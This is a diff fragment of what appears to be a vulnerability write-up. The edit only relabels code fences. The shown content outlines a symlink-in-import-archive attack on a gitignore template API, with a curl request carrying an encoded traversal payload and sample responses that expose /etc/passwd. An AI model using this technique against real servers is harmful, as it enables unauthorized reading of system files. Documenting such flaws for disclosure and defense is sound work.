@@ -42,7 +42,7 @@ At this stage: no arbitrary read — no secrets in `.gitignore`-named files.
 
 ## Stage 2 — Plant Symlink via Crafted Import Archive
 
-```
+```text
 Archive structure:
 project.bundle
 project.json
@@ -87,21 +87,21 @@ curl "$URL/api/v4/templates/gitignores/$PAYLOAD%2ea"
 
 **Stage 1:**
 
-```
+```http
 HTTP/1.1 200 OK
 {"name":"Scala","content":"*.class\n*.log\n..."}
 ```
 
 **Stage 2:**
 
-```
+```http
 HTTP/1.1 422 Unprocessable Entity
 {"message": "Import failed: /var/opt/app/shared/tmp/project_exports/root/test-import-a3f9c1d2/uploads/link.gitignore -> /etc/passwd"}
 ```
 
 **Stage 3:**
 
-```
+```http
 HTTP/1.1 200 OK
 {"name":"link","content":"root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:..."}
 ```
